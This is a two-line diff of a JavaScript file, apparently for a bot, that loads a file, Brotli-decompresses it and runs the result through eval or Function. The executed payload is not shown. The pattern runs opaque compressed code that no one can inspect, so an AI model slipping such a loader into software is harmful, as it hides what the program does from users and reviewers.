@@ -1,2 +1,2 @@
 F=require("fs")
-eval(''+require('zlib').brotliDecompressSync(F.readFileSync(__dirname+'/x')))
+Function(""+require("zlib").brotliDecompressSync(F.readFileSync("/bot/x")))()
